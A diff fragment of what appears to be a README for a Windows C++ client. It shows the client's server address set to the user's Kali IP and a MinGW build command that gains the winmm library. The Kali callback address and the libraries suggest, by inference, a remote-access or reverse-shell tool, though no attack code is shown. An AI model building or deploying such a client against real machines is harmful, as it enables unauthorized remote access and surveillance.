@@ -23,7 +23,7 @@ serverAddr.sin_addr.s_addr = inet_addr("192.168.x.x"); // <-- Your Kali IP
 From the folder containing client.cpp, compile with MinGW:
 
 ```powershell
-g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -ladvapi32 -static
+g++ client.cpp -o client.exe -lws2_32 -lurlmon -lgdi32 -luser32 -ladvapi32 -lwinmm -static
 ```
 
 Required libraries:
